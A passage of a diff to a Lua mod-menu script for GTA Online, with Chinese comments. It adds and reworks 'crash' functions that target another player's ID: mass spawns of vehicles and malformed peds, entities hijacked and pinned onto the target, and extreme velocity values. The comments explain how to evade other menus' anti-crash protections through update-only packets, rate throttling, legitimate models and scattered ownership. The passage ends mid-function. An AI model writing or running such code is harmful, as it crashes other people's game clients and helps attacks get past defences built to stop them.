+    ------------------------------------------------------------------ 9. 圣裁V1（5 轮碎片 + 5 棵同步树 + 60 架 Hunter 环绕）
     local function crashHolyV1(pid)
         local pos = getTargetPos(pid)
         if not pos then return false, "目标无效" end
@@ -2557,7 +2264,7 @@ do
         return true, "圣裁V1 碎片" .. tostring(frags) .. " 载具" .. tostring(veh)
     end
 
-    ------------------------------------------------------------------ 14. 圣裁V2（5 轮碎片 + 5 棵同步树 + 60 Hunter + 60 avenger2 双环）
+    ------------------------------------------------------------------ 10. 圣裁V2（5 轮碎片 + 5 棵同步树 + 60 Hunter + 60 avenger2 双环）
     local function crashHolyV2(pid)
         local pos = getTargetPos(pid)
         if not pos then return false, "目标无效" end
@@ -2595,371 +2302,113 @@ do
         return true, "圣裁V2 碎片" .. tostring(frags) .. " 载具" .. tostring(veh)
     end
 
-    ------------------------------------------------------------------ 15. 附骨Ped风暴（无效/动物 Ped 隐形附到目标骨骼，10 轮 200 个）
-    local PED_BONE_INVALID = {
-        "slod_human", "slod_large_quadped", "slod_small_quadped",
-        "player_zero", "player_one", "player_two",
-        "mp_m_freemode_01", "mp_f_freemode_01",
-        "cs_movpremf_01", "cs_movpremmale",
-    }
-    local PED_BONE_ANIMALS = {
-        "a_c_chop", "a_c_rottweiler", "a_c_mtlion", "a_c_deer", "a_c_boar",
-        "a_c_cow", "a_c_husky", "a_c_cat_01", "a_c_chickenhawk", "a_c_cormorant",
-    }
-    local PED_BONE_SLOTS = { 0, 24818, 24817, 24816, 31086 }
+    ------------------------------------------------------------------ 11. 对象池崩溃（切尔诺伯格 + 特殊 Ped + 组件越界，五段加量循环）
+    local POOL_CRASH_VEH = -1006919392
+    local POOL_CRASH_PED = 0x0D7114C9
+    local POOL_VEH_COUNT = 120
+    local POOL_PED_COUNT = 110
 
-    local function crashPedBone(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        selfMoveAwayFrom(pos, 500, "附骨Ped")
-        local invalid = preloadModelSet(PED_BONE_INVALID, 2200)
-        local animals = preloadModelSet(PED_BONE_ANIMALS, 2200)
-        if #invalid == 0 and #animals == 0 then return false, "模型加载失败" end
-        local spawned, attached = 0, 0
-        local list = {}
-        local function attachOne(mh, pedType, p, tp)
+    local function spawnPoolSet(pid, kind, hash, count, zOffset, badLevel, list)
+        local p = getTargetPos(pid)
+        if not p then return 0 end
+        local n = 0
+        for i = 1, count do
             local h = 0
-            pcall(function()
-                h = GTA.CreatePed(mh, pedType,
-                    p.x + (math.random() - 0.5) * 1.2,
-                    p.y + (math.random() - 0.5) * 1.2,
-                    p.z + 0.4, 0.0, true, false) or 0
-            end)
-            if type(h) ~= "number" or h == 0 then return end
-            spawned = spawned + 1
-            trackAdd(h)
-            list[#list + 1] = h
-            local bone = PED_BONE_SLOTS[math.random(1, #PED_BONE_SLOTS)]
-            local ok = pcall(function()
-                ENTITY.SET_ENTITY_AS_MISSION_ENTITY(h, true, true)
-                ENTITY.SET_ENTITY_INVINCIBLE(h, true)
-                PED.SET_PED_CAN_RAGDOLL(h, false)
-                PED.SET_BLOCKING_OF_NON_TEMPORARY_EVENTS(h, true)
-                ENTITY.SET_ENTITY_VISIBLE(h, false, false)
-                PED.SET_PED_CAN_BE_TARGETTED(h, false)
-                ENTITY.ATTACH_ENTITY_TO_ENTITY(h, tp, bone,
-                    (math.random() - 0.5) * 0.8,
-                    (math.random() - 0.5) * 0.8,
-                    (math.random() - 0.5) * 0.8,
-                    math.random(0, 360) + 0.0,
-                    math.random(0, 360) + 0.0,
-                    math.random(0, 360) + 0.0,
-                    false, false, false, true, 2, true, 0)
-                ENTITY.PROCESS_ENTITY_ATTACHMENTS(h)
-            end)
-            if ok then attached = attached + 1 end
-            forceNet(h, "ped", pid)
-        end
-        for round = 1, 10 do
-            local p = getTargetPos(pid)
-            local tp = getTargetPedHandle(pid)
-            if not p or tp == 0 then break end
-            for _, mh in ipairs(invalid) do
-                attachOne(mh, 26, p, tp)
-                Script.Yield(6)
-            end
-            for _, mh in ipairs(animals) do
-                attachOne(mh, 28, p, tp)
-                Script.Yield(6)
-            end
-            Script.Yield(120)
-        end
-        for _, mh in ipairs(invalid) do unloadModel(mh) end
-        for _, mh in ipairs(animals) do unloadModel(mh) end
-        if spawned == 0 then return false, "附骨 Ped 生成失败" end
-        Script.Yield(6000)
-        for _, h in ipairs(list) do
-            if ENTITY.DOES_ENTITY_EXIST(h) then
-                pcall(function() ENTITY.DETACH_ENTITY(h, true, true) end)
-                crashDeleteEntity(h)
-            end
-            Script.Yield(2)
-        end
-        return true, "附骨Ped " .. tostring(attached) .. "/" .. tostring(spawned) .. " 个"
-    end
-
-    ------------------------------------------------------------------ 16. 载具附身风暴（全战局载具持续吸到目标身上，8 秒后解挂）
-    local function collectPoolVehicles()
-        local out = {}
-        if type(PoolMgr) ~= "table" then return out end
-        local cnt = 0
-        pcall(function()
-            if type(PoolMgr.GetCurrentVehicleCount) == "function" then
-                cnt = PoolMgr.GetCurrentVehicleCount() or 0
-            end
-        end)
-        if type(cnt) ~= "number" or cnt <= 0 then return out end
-        if cnt > 300 then cnt = 300 end
-        for i = 0, cnt - 1 do
-            local vh = 0
-            pcall(function()
-                local vp = nil
-                if type(PoolMgr.GetCVehicle) == "function" then vp = PoolMgr.GetCVehicle(i) end
-                if vp ~= nil then
-                    if type(vp) == "number" then
-                        vh = vp
-                    else
-                        vh = GTA.PointerToHandle(vp) or 0
-                    end
-                end
-            end)
-            if type(vh) == "number" and vh ~= 0 then
-                local ex = false
-                pcall(function() ex = ENTITY.DOES_ENTITY_EXIST(vh) == true end)
-                if ex then out[#out + 1] = vh end
-            end
-            if i % 40 == 0 then Script.Yield(1) end
-        end
-        return out
-    end
-
-    local function crashVehHijack(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        local lped = getLocalPedHandle()
-        local myVeh = 0
-        if lped ~= 0 then
-            pcall(function() myVeh = PED.GET_VEHICLE_PED_IS_IN(lped, false) or 0 end)
-        end
-        local attached = {}
-        local attachCount = 0
-        local endT = nowSeconds() + 8
-        local guard = 0
-        while nowSeconds() < endT and guard < 40 do
-            guard = guard + 1
-            local tp = getTargetPedHandle(pid)
-            if tp == 0 then break end
-            local vehs = collectPoolVehicles()
-            for _, veh in ipairs(vehs) do
-                if veh ~= myVeh then
-                    pcall(function()
-                        if not ENTITY.DOES_ENTITY_EXIST(veh) then return end
-                        NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(veh)
-                        ENTITY.SET_ENTITY_AS_MISSION_ENTITY(veh, true, true)
-                        ENTITY.SET_ENTITY_DYNAMIC(veh, true)
-                        VEHICLE.SET_VEHICLE_ENGINE_ON(veh, true, true, true)
-                        VEHICLE.SET_VEHICLE_FORWARD_SPEED(veh, 45.0 + math.random(-10, 20))
-                        Natives.InvokeVoid(0x6B9BBD38AB0796DF, veh, tp, 0,
-                            (math.random() - 0.5) * 1.4,
-                            (math.random() - 0.5) * 1.4,
-                            (math.random() - 0.5) * 1.4,
-                            0.0, 0.0, 0.0,
-                            false, false, true, false, 2, false, 0)
-                    end)
-                    if not attached[veh] then
-                        attached[veh] = true
-                        attachCount = attachCount + 1
-                    end
-                end
-            end
-            Script.Yield(250)
-        end
-        for veh, _ in pairs(attached) do
-            pcall(function()
-                if ENTITY.DOES_ENTITY_EXIST(veh) then
-                    ENTITY.DETACH_ENTITY(veh, true, true)
-                    VEHICLE.SET_VEHICLE_ENGINE_ON(veh, false, true, false)
-                end
-            end)
-            Script.Yield(2)
-        end
-        if attachCount == 0 then return false, "战局内没有可附身的载具" end
-        return true, "附身载具 " .. tostring(attachCount) .. " 辆"
-    end
-
-    ------------------------------------------------------------------ 17. 霓虹叠车（90 辆德罗索 + 司机重叠在目标面前，霓虹/车灯全开）
-    local DELUXO_CRASH_HASH = 1483171323
-
-    local function crashDeluxoStack(pid)
-        local pos, tped = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        local hash = J("deluxo", DELUXO_CRASH_HASH)
-        if not loadModelSafe(hash, 150) then return false, "德罗索模型加载失败" end
-        local spawnPos = { x = pos.x, y = pos.y, z = pos.z }
-        local vehicleHeading = 0.0
-        local tpos = tryCall(function() return ENTITY.GET_OFFSET_FROM_ENTITY_IN_WORLD_COORDS(tped, 0.0, 3.0, 0.0) end)
-        if type(tpos) == "table" and type(tpos.x) == "number" and type(tpos.y) == "number" and type(tpos.z) == "number" then
-            spawnPos = { x = tpos.x, y = tpos.y, z = tpos.z }
-        end
-        local hd = tryCall(function() return ENTITY.GET_ENTITY_HEADING(tped) end)
-        if type(hd) == "number" then vehicleHeading = hd + 180.0 end
-        local vehs, peds = {}, {}
-        for i = 1, 90 do
-            local ped = 0
-            pcall(function() ped = PED.CREATE_RANDOM_PED(spawnPos.x, spawnPos.y, spawnPos.z) or 0 end)
-            if type(ped) == "number" and ped ~= 0 then
-                peds[#peds + 1] = ped
-                trackAdd(ped)
+            if kind == "veh" then
                 pcall(function()
-                    ENTITY.SET_ENTITY_INVINCIBLE(ped, true)
-                    ENTITY.SET_ENTITY_AS_MISSION_ENTITY(ped, true, true)
+                    h = GTA.SpawnVehicle(hash, p.x, p.y, p.z + (zOffset or 0.0), 0.0, true, false) or 0
+                end)
+            else
+                pcall(function()
+                    h = GTA.CreatePed(hash, 26, p.x, p.y, p.z, 0.0, true, false) or 0
                 end)
             end
-            local veh = 0
-            pcall(function()
-                veh = GTA.SpawnVehicle(hash, spawnPos.x, spawnPos.y, spawnPos.z, vehicleHeading, true, false) or 0
-            end)
-            if type(veh) == "number" and veh ~= 0 then
-                local exists = false
-                pcall(function() exists = ENTITY.DOES_ENTITY_EXIST(veh) == true end)
-                if exists then
-                    vehs[#vehs + 1] = veh
-                    trackAdd(veh)
-                    forceNet(veh, "veh", pid)
-                    if crashNetworkRQ(veh) then
-                        pcall(function()
-                            ENTITY.SET_ENTITY_COLLISION(veh, false, true)
-                            ENTITY.FREEZE_ENTITY_POSITION(veh, true)
-                            ENTITY.SET_ENTITY_INVINCIBLE(veh, true)
-                            if ped ~= 0 and ENTITY.DOES_ENTITY_EXIST(ped) then
-                                PED.SET_PED_INTO_VEHICLE(ped, veh, -1)
-                            end
-                            VEHICLE.SET_VEHICLE_ENGINE_ON(veh, true, true, false)
-                            for m = 0, 3 do VEHICLE.SET_VEHICLE_NEON_ENABLED(veh, m, true) end
-                            VEHICLE.SET_VEHICLE_LIGHTS(veh, 3)
-                        end)
-                    end
-                end
-            end
-            Script.Yield(120)
-        end
-        unloadModel(hash)
-        if #vehs == 0 then return false, "德罗索生成失败" end
-        Script.Yield(15000)
-        for pass = 1, 3 do
-            for _, ped in ipairs(peds) do
-                if ENTITY.DOES_ENTITY_EXIST(ped) then
-                    crashNetworkRQ(ped)
-                    crashDeleteEntity(ped)
-                end
-            end
-            for _, veh in ipairs(vehs) do
-                if ENTITY.DOES_ENTITY_EXIST(veh) then
-                    crashNetworkRQ(veh)
-                    pcall(function() ENTITY.FREEZE_ENTITY_POSITION(veh, false) end)
-                    crashDeleteEntity(veh)
-                end
-            end
-            Script.Yield(500)
-        end
-        return true, "叠车 " .. tostring(#vehs) .. " 辆 / 司机 " .. tostring(#peds)
-    end
-
-    ------------------------------------------------------------------ 18. 火箭齐射（136 辆切尔诺伯格砸向目标 + 20 发重型爆炸）
-    local CHERNOBOG_CRASH_HASH = -692292317
-
-    local function crashRocketRain(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        if not loadModelSafe(CHERNOBOG_CRASH_HASH, 150) then return false, "切尔诺伯格模型加载失败" end
-        local list, spawned = {}, 0
-        for i = 1, 136 do
-            local p = getTargetPos(pid)
-            if not p then break end
-            local veh = 0
-            pcall(function()
-                veh = GTA.SpawnVehicle(CHERNOBOG_CRASH_HASH, p.x, p.y, p.z + 5.0,
-                    math.random(0, 360) + 0.0, true, true) or 0
-            end)
-            if type(veh) == "number" and veh ~= 0 then
-                spawned = spawned + 1
-                list[#list + 1] = veh
-                trackAdd(veh)
-                pcall(function() ENTITY.SET_ENTITY_AS_MISSION_ENTITY(veh, true, true) end)
-                forceNet(veh, "veh", pid)
-                pcall(function() ENTITY.SET_ENTITY_VELOCITY(veh, 0.0, 0.0, -5000.0) end)
-            end
-            if i % 50 == 0 then Script.Yield(2) end
-        end
-        unloadModel(CHERNOBOG_CRASH_HASH)
-        local booms = 0
-        for i = 1, 20 do
-            local p = getTargetPos(pid)
-            if not p then break end
-            pcall(function()
-                FIRE.ADD_EXPLOSION(
-                    p.x + math.random(-10, 10) + 0.0,
-                    p.y + math.random(-10, 10) + 0.0,
-                    p.z + math.random(5, 15) + 0.0,
-                    29, 300.0, true, false, 2.5, false)
-            end)
-            booms = booms + 1
-            Script.Yield(30)
-        end
-        if spawned == 0 then return false, "切尔诺伯格生成失败" end
-        Script.Yield(8000)
-        for _, v in ipairs(list) do
-            if ENTITY.DOES_ENTITY_EXIST(v) then crashDeleteEntity(v) end
-            Script.Yield(2)
-        end
-        return true, "火箭 " .. tostring(spawned) .. " 辆 / 爆炸 " .. tostring(booms)
-    end
-
-    ------------------------------------------------------------------ 19. 自爆机群（120 架美杜莎重叠在目标上空 80m，逐架引爆 + 爆炸）
-    local MEDUSA_CRASH_HASH = 1077420264
-
-    local function crashMedusaBoom(pid)
-        local pos = getTargetPos(pid)
-        if not pos then return false, "目标无效" end
-        if not loadModelSafe(MEDUSA_CRASH_HASH, 150) then return false, "美杜莎模型加载失败" end
-        local sx, sy, sz = pos.x, pos.y, pos.z + 80.0
-        local list, spawned = {}, 0
-        for i = 1, 120 do
-            local veh = 0
-            pcall(function()
-                veh = GTA.SpawnVehicle(MEDUSA_CRASH_HASH, sx, sy, sz, 0.0, true, false) or 0
-            end)
-            if type(veh) == "number" and veh ~= 0 then
-                spawned = spawned + 1
-                list[#list + 1] = veh
-                trackAdd(veh)
-                forceNet(veh, "veh", pid)
-                if crashNetworkRQ(veh) then
+            if type(h) == "number" and h ~= 0 then
+                n = n + 1
+                list[#list + 1] = h
+                trackAdd(h)
+                pcall(function()
+                    ENTITY.SET_ENTITY_AS_MISSION_ENTITY(h, true, true)
+                    ENTITY.FREEZE_ENTITY_POSITION(h, true)
+                    ENTITY.SET_ENTITY_INVINCIBLE(h, true)
+                end)
+                if kind == "ped" then
                     pcall(function()
-                        ENTITY.SET_ENTITY_AS_MISSION_ENTITY(veh, true, true)
-                        ENTITY.SET_ENTITY_COLLISION(veh, true, true)
-                        ENTITY.SET_ENTITY_HAS_GRAVITY(veh, true)
-                        ENTITY.FREEZE_ENTITY_POSITION(veh, false)
-                        VEHICLE.SET_VEHICLE_ENGINE_HEALTH(veh, -4000.0)
-                        VEHICLE.SET_VEHICLE_BODY_HEALTH(veh, 0.0)
-                        VEHICLE.SET_VEHICLE_PETROL_TANK_HEALTH(veh, -4000.0)
-                        for doorId = 0, 6 do
-                            VEHICLE.SET_VEHICLE_DOOR_BROKEN(veh, doorId, true)
-                        end
-                        VEHICLE.EXPLODE_VEHICLE(veh, true, false)
-                        local vp = ENTITY.GET_ENTITY_COORDS(veh, true)
-                        if vp and type(vp.x) == "number" then
-                            FIRE.ADD_EXPLOSION(vp.x, vp.y, vp.z, 7, 1.0, true, false, 0.0)
+                        PED.SET_PED_COMPONENT_VARIATION(h, 0, 0, 9, 0)
+                        if (badLevel or 0) >= 2 then
+                            PED.SET_PED_COMPONENT_VARIATION(h, 1, 0, 9, 0)
+                            PED.SET_PED_COMPONENT_VARIATION(h, 3, 0, 9, 0)
+                            PED.SET_PED_COMPONENT_VARIATION(h, 4, 0, 9, 0)
+                            PED.SET_PED_COMPONENT_VARIATION(h, 6, 0, 9, 0)
+                            PED.SET_PED_COMPONENT_VARIATION(h, 11, 0, 9, 0)
                         end
                     end)
-                    Script.Yield(100)
-                    pcall(function() ENTITY.FREEZE_ENTITY_POSITION(veh, true) end)
                 end
+                forceNet(h, kind == "veh" and "veh" or "ped", pid)
             end
-            Script.Yield(30)
-            if i % 20 == 0 then Script.Yield(20) end
+            if i % 8 == 0 then Script.Yield(1) end
         end
-        unloadModel(MEDUSA_CRASH_HASH)
-        if spawned == 0 then return false, "美杜莎生成失败" end
-        Script.Yield(10000)
-        for _, v in ipairs(list) do
-            if ENTITY.DOES_ENTITY_EXIST(v) then crashDeleteEntity(v) end
-            Script.Yield(3)
+        return n
+    end
+
+    local function flushPoolSet(list)
+        for _, h in ipairs(list) do
+            if ENTITY.DOES_ENTITY_EXIST(h) then crashDeleteEntity(h) end
+            Script.Yield(1)
         end
-        return true, "自爆机群 " .. tostring(spawned) .. " 架"
+    end
+
+    local function crashPoolCrash(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        local total = 0
+        -- 第一段：120 辆高空切尔诺伯格 + 110 个组件越界 Ped
+        local sky, peds = {}, {}
+        total = total + spawnPoolSet(pid, "veh", POOL_CRASH_VEH, POOL_VEH_COUNT, 1010.0, 0, sky)
+        total = total + spawnPoolSet(pid, "ped", POOL_CRASH_PED, POOL_PED_COUNT, 0.0, 1, peds)
+        Script.Yield(2000)
+        flushPoolSet(peds)
+        -- 第二段：再来 110 个 Ped
+        peds = {}
+        total = total + spawnPoolSet(pid, "ped", POOL_CRASH_PED, POOL_PED_COUNT, 0.0, 1, peds)
+        Script.Yield(2000)
+        flushPoolSet(peds)
+        flushPoolSet(sky)
+        -- 第三段：120 辆切尔诺伯格直接压目标
+        local ground = {}
+        total = total + spawnPoolSet(pid, "veh", POOL_CRASH_VEH, POOL_VEH_COUNT, 0.0, 0, ground)
+        Script.Yield(2000)
+        flushPoolSet(ground)
+        -- 第四段：110 个多槽位组件越界 Ped
+        peds = {}
+        total = total + spawnPoolSet(pid, "ped", POOL_CRASH_PED, POOL_PED_COUNT, 0.0, 2, peds)
+        Script.Yield(2200)
+        flushPoolSet(peds)
+        -- 第五段：地面车群 + 组件越界 Ped 同时压
+        local mixV, mixP = {}, {}
+        total = total + spawnPoolSet(pid, "veh", POOL_CRASH_VEH, POOL_VEH_COUNT, 0.0, 0, mixV)
+        total = total + spawnPoolSet(pid, "ped", POOL_CRASH_PED, POOL_PED_COUNT, 0.0, 2, mixP)
+        Script.Yield(2500)
+        flushPoolSet(mixV)
+        flushPoolSet(mixP)
+        if total == 0 then return false, "对象池实体生成失败" end
+        return true, "对象池崩溃 " .. tostring(total) .. " 个实体"
     end
 
     ------------------------------------------------------------------ 观看玩家（原生观战 NETWORK_SET_IN_SPECTATOR_MODE · 开关式）
     local Spectate = {
         want = false, active = false, pid = -1, activePid = -1, name = "",
-        lastPed = 0, miss = 0,
+        lastPed = 0, miss = 0, locked = false,
     }
 
     local function clearSpectateNative(ped)
         local hp = type(ped) == "number" and ped or 0
         pcall(function() NETWORK.NETWORK_SET_IN_SPECTATOR_MODE(false, hp) end)
+        pcall(function() NETWORK.NETWORK_SET_IN_SPECTATOR_MODE_EXTENDED(false, hp, false) end)
         pcall(function() NETWORK.NETWORK_SET_IN_SPECTATOR_MODE(false, 0) end)
+        pcall(function() NETWORK.NETWORK_SET_IN_SPECTATOR_MODE_EXTENDED(false, 0, false) end)
         pcall(function() HUD.SET_MINIMAP_IN_SPECTATOR_MODE(false, hp) end)
+        pcall(function() HUD.SET_MINIMAP_IN_SPECTATOR_MODE(false, 0) end)
     end
 
     local function stopSpectate(silent)
@@ -2978,6 +2427,11 @@ do
 
     -- 开关切换：只改状态，原生调用全部交给游戏线程的 spectateLoop
     local function toggleSpectate(pid, name)
+        -- 崩溃执行期间禁止进入观战：本地相机会重新绑回目标 Ped，被崩溃波及即自崩
+        if Spectate.locked or (Crash.running or 0) > 0 then
+            crashToast("观看", "崩溃执行中，禁止观战（会自崩）", 2000)
+            return false
+        end
         if Spectate.want and Spectate.pid == pid then
             stopSpectate(false)
             return false
@@ -3003,6 +2457,7 @@ do
     end
 
     local function enterSpectateNative()
+        if Spectate.locked or (Crash.running or 0) > 0 then return false, "崩溃执行中，已禁用观战" end
         local pid = Spectate.pid
         if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
         if pid == Online.myId then return false, "不能观看自己" end
@@ -3046,6 +2501,18 @@ do
     end
 
     local function spectateLoop()
+        -- 崩溃执行期间强拆观战：不保留任何原生观战跟随，避免相机引用被攻击实体
+        if Spectate.locked or (Crash.running or 0) > 0 then
+            if Spectate.active or Spectate.want then
+                clearSpectateNative(Spectate.lastPed)
+                Spectate.active = false
+                Spectate.activePid = -1
+                Spectate.lastPed = 0
+                Spectate.miss = 0
+                Spectate.want = false
+            end
+            return
+        end
         if Spectate.active and (not Spectate.want or Spectate.activePid ~= Spectate.pid) then
             clearSpectateNative(Spectate.lastPed)
             Spectate.active = false
@@ -3088,25 +2555,2026 @@ do
     Crash.cleanupTracked = cleanupCrashTracked
     Crash.log = crashLog
     Crash.toast = crashToast
+
+    ------------------------------------------------------------------ 第七代崩溃引擎：实体叠加 · 抗防护
+    -- 思路（针对"别的菜单会防护实体叠加"重新设计）：
+    --   常规实体叠加 = 新建一堆实体 → 对端在 CAN_APPLY_NODE_DATA 里按 创建包 / 模型黑名单 /
+    --   速率 / 数量 直接拒绝，堆得再多也落不了地。本代不堆"新建"，改打四个盲区：
+    --   A 寄生已有实体（6 项）：池子里已经存在、已经同步给目标的实体（街上载具 / 行人 / 道具）
+    --     不产生任何创建包，只产生更新包，isCreate 防护整条失效；抢控制权 + 钉选 + 极值改写。
+    --   B 钉选与拓扑（6 项）：SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER 是"让对端本地保留克隆"
+    --     的开关，对端克隆由它自己的引擎本地创建，不走收到的创建包；钉选/取消反复抖动 = 对端
+    --     本地反复克隆销毁；永久钉选 = 克隆池只进不出；互附成环 / 深链 / 扇出 / 非法骨骼
+    --     只用 2~80 个实体，靠结构而不是数量。
+    --   C 物理极值叠加（3 项）：同点堆叠 + 质量 / 角速度 / 四元数写极值，打碰撞与刚体求解。
+    --   D 反检测叠加（5 项）：慢滴（低于洪泛阈值）、抖动间隔、类型轮换、只用合法模型、
+    --     归属分散，专门绕开"按速率 / 按类型 / 按模型 / 按发送者"的计数型防护。
+    --   自保：本机 Ped / 观战目标 Ped 永不作为宿主；实体照旧走 trackAdd，结束后统一清理。
+
+    local function crash7LocalPid()
+        local id = -1
+        pcall(function() id = GTA.GetLocalPlayerId() or -1 end)
+        if type(id) ~= "number" or id < 0 or id > 31 then id = Online.myId end
+        if type(id) ~= "number" or id < 0 or id > 31 then id = getLocalPlayerIdSafe() end
+        if type(id) ~= "number" or id < 0 or id > 31 then id = 0 end
+        return id
+    end
+
+    local function crash7LocalPed()
+        local ped = 0
+        pcall(function() ped = PLAYER.PLAYER_PED_ID() or 0 end)
+        if type(ped) ~= "number" or ped == 0 then
+            ped = 0
+            pcall(function()
+                local lp = GTA.GetLocalPed()
+                if lp then ped = GTA.PointerToHandle(lp) or 0 end
+            end)
+        end
+        if type(ped) ~= "number" then ped = 0 end
+        return ped
+    end
+
+    -- 池子返回的可能是句柄，也可能是 CPointer / CPhysical 对象，统一转成实体句柄。
+    local function crash7Handle(raw)
+        if type(raw) == "number" then return raw end
+        if raw == nil then return 0 end
+        local h = 0
+        pcall(function() h = GTA.PointerToHandle(raw) or 0 end)
+        if type(h) ~= "number" or h == 0 then
+            pcall(function()
+                local addr = raw:GetAddress()
+                h = GTA.PointerToHandle(addr) or 0
+            end)
+        end
+        if type(h) ~= "number" then h = 0 end
+        return h
+    end
+
+    -- 本机 Ped / 目标 Ped / 观战目标 Ped 一律不作为攻击实体。
+    local function crash7Safe(ent, pid)
+        if type(ent) ~= "number" or ent == 0 then return false end
+        if ent == crash7LocalPed() then return false end
+        local tped = 0
+        pcall(function() tped = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(pid) or 0 end)
+        if tped ~= 0 and ent == tped then return false end
+        local spec = Crash.spectate
+        if type(spec) == "table" and type(spec.pid) == "number" and spec.pid >= 0 then
+            local sp = 0
+            pcall(function() sp = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(spec.pid) or 0 end)
+            if sp ~= 0 and ent == sp then return false end
+        end
+        return true
+    end
+
+    -- 从游戏池里抓"已经存在且已联网"的实体（寄生用，不产生任何创建包）。
+    local function crash7Grab(kind, maxN, pid, used)
+        local out = {}
+        if not PoolMgr then return out end
+        local getter = PoolMgr["GetC" .. kind] or PoolMgr["Get" .. kind]
+        if type(getter) ~= "function" then return out end
+        local n = poolCount(kind)
+        if type(n) ~= "number" or n <= 0 then return out end
+        for i = 1, n do
+            if #out >= maxN then break end
+            local raw = nil
+            pcall(function() raw = getter(i) end)
+            local h = crash7Handle(raw)
+            if h ~= 0 and not used[h] and crash7Safe(h, pid) then
+                local netId = 0
+                pcall(function() netId = NETWORK.NETWORK_GET_NETWORK_ID_FROM_ENTITY(h) or 0 end)
+                if type(netId) == "number" and netId > 0 then
+                    used[h] = true
+                    out[#out + 1] = h
+                end
+            end
+        end
+        return out
+    end
+
+    local function crash7NetId(ent, kind)
+        local netId = 0
+        pcall(function()
+            if kind == "ped" then
+                netId = NETWORK.PED_TO_NET(ent) or 0
+            elseif kind == "veh" then
+                netId = NETWORK.VEH_TO_NET(ent) or 0
+            else
+                netId = NETWORK.OBJ_TO_NET(ent) or 0
+            end
+            if netId == 0 then netId = NETWORK.NETWORK_GET_NETWORK_ID_FROM_ENTITY(ent) or 0 end
+        end)
+        if type(netId) ~= "number" then netId = 0 end
+        return netId
+    end
+
+    -- 抢控制权 + 锁迁移 + 钉选给目标（让目标本地保留克隆）。
+    local function crash7Net(ent, kind, pid, keepColl)
+        local netId = 0
+        pcall(function()
+            NETWORK.NETWORK_REQUEST_CONTROL_OF_ENTITY(ent)
+            netId = crash7NetId(ent, kind)
+            if netId > 0 then
+                NETWORK.SET_NETWORK_ID_CAN_MIGRATE(netId, false)
+                if type(pid) == "number" and pid >= 0 and pid <= 31 then
+                    NETWORK.SET_NETWORK_ID_ALWAYS_EXISTS_FOR_PLAYER(netId, pid, true)
+                end
+            end
+            if not keepColl then
+                pcall(function() NETWORK.SET_ENTITY_LOCALLY_INVISIBLE(ent) end)
+                pcall(function() ENTITY.SET_ENTITY_COLLISION(ent, false, false) end)
+            end
+        end)
+        return netId
+    end
+
+    local function crash7Place(ent, x, y, z)
+        local ok = pcall(function()
+            ENTITY.SET_ENTITY_COORDS_NO_OFFSET(ent, x, y, z, false, false, false)
+        end)
+        return ok
+    end
+
+    local function crash7Spawn(kind, hash, x, y, z, heading)
+        if type(hash) ~= "number" or hash == 0 then return 0 end
+        local h = 0
+        pcall(function()
+            if kind == "veh" then
+                h = GTA.SpawnVehicle(hash, x, y, z, heading or 0.0, true, false) or 0
+            elseif kind == "ped" then
+                h = GTA.CreatePed(hash, 26, x, y, z, heading or 0.0, true, false) or 0
+            elseif kind == "world" then
+                h = GTA.CreateWorldObject(hash, x, y, z, true, true) or 0
+            else
+                h = GTA.CreateObject(hash, x, y, z, true, true) or 0
+            end
+        end)
+        if type(h) ~= "number" then h = 0 end
+        if h ~= 0 then
+            trackAdd(h)
+            pcall(function() ENTITY.SET_ENTITY_AS_MISSION_ENTITY(h, true, true) end)
+        end
+        return h
+    end
+
+    local function crash7EntObj(ent)
+        local obj = nil
+        pcall(function()
+            local ptr = GTA.HandleToPointer(ent)
+            if ptr then obj = CEntity.FromAddress(ptr:GetAddress()) end
+        end)
+        return obj
+    end
+
+    -- 模型池：只用最常见的合法模型，模型黑名单不命中。
+    local CRASH7_VEH = {
+        J("adder", 0xB779A091), J("zentorno", 0xAC5DF515), J("police", 0x79FBB0C5),
+        J("dinghy", 0x107F392C), J("buzzard", 0x2F03547B), J("chernobog", 0xD6BC7523),
+        J("insurgent", 0x9114EADA), J("rhino", 0x2EA68690),
+    }
+    local CRASH7_LEGIT_VEH = {
+        J("adder", 0xB779A091), J("zentorno", 0xAC5DF515), J("police", 0x79FBB0C5),
+        J("dinghy", 0x107F392C), J("buzzard", 0x2F03547B),
+    }
+    local CRASH7_OBJ = {
+        J("prop_bench_01a", 0), J("prop_bin_01a", 0),
+        J("prop_beach_bbq", 0), J("prop_barrel_02a", 0),
+    }
+    local CRASH7_LEGIT_OBJ = {
+        J("prop_bench_01a", 0), J("prop_bin_01a", 0), J("prop_beach_bbq", 0),
+    }
+    local CRASH7_PED = {
+        J("a_m_y_business_01", 0), J("s_m_y_cop_01", 0), J("a_m_m_farmer_01", 0),
+    }
+
+    ------------------------------------------------------------------ 1. 寄生载具崩溃
+    -- 抓池子里已渲染的联网载具（不新建、不产生创建包），钉选给目标后全部挪到目标脚下、
+    -- 速度 ±300、角速度 ±3.4e38、碰撞全开：目标收到的是"已存在实体"的更新包，isCreate 防护不触发。
+    local function crash7Paraveh(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        crashShieldOn("寄生载具")
+        local used = {}
+        local ents = crash7Grab("Vehicle", 40, pid, used)
+        if #ents == 0 then return false, "附近无可寄生载具" end
+        local pinned, moved = 0, 0
+        for i = 1, #ents do
+            local e = ents[i]
+            if crash7Net(e, "veh", pid, true) > 0 then pinned = pinned + 1 end
+            local a = (i / #ents) * 6.28318
+            if crash7Place(e, pos.x + math.cos(a) * 0.25, pos.y + math.sin(a) * 0.25, pos.z + 0.15) then
+                moved = moved + 1
+            end
+            pcall(function() ENTITY.SET_ENTITY_VELOCITY(e, (math.random() - 0.5) * 300.0, (math.random() - 0.5) * 300.0, 80.0) end)
+            pcall(function() ENTITY.SET_ENTITY_ANGULAR_VELOCITY(e, 3.4e38, -3.4e38, 3.4e38) end)
+            pcall(function() ENTITY.SET_ENTITY_COLLISION(e, true, true) end)
+            Script.Yield(4)
+        end
